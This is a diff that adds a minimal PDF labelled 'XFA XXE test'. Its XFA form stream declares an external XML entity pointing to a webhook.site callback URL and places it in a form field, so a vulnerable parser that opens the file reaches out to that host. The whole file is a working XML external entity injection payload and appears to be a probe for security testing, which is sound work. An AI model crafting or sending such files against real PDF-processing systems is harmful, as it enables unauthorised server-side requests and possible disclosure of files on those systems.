@@ -1,0 +1,48 @@
+%PDF-1.7
+%‚„œ”
+1 0 obj
+<</Type/Catalog/Pages 2 0 R/AcroForm 6 0 R>>
+endobj
+2 0 obj
+<</Type/Pages/Count 1/Kids[3 0 R]>>
+endobj
+3 0 obj
+<</Type/Page/Parent 2 0 R/MediaBox[0 0 300 300]/Resources<<>>/Contents 4 0 R>>
+endobj
+4 0 obj
+<</Length 42>>stream
+BT /F1 10 Tf 10 20 Td (XFA XXE test) Tj ET
+endstream
+endobj
+5 0 obj
+<</Length 393>>stream
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE xdp:xdp [
+  <!ENTITY xxe SYSTEM "https://webhook.site/db27b173-81b2-464d-977b-fef30b175ad2/xfa_xxe_XFA_1797962550">
+]>
+<xdp:xdp xmlns:xdp="http://ns.adobe.com/xdp/">
+<template xmlns="http://www.xfa.org/schema/xfa-template/3.3/">
+<subform name="form1">
+<field name="f1"><value><text>&xxe;</text></value></field>
+</subform>
+</template>
+</xdp:xdp>
+endstream
+endobj
+6 0 obj
+<</Fields[]/XFA 5 0 R>>
+endobj
+xref
+0 7
+0000000000 65535 f 
+0000000015 00000 n 
+0000000075 00000 n 
+0000000126 00000 n 
+0000000220 00000 n 
+0000000309 00000 n 
+0000000750 00000 n 
+trailer
+<</Size 7/Root 1 0 R>>
+startxref
+789
+%%EOF
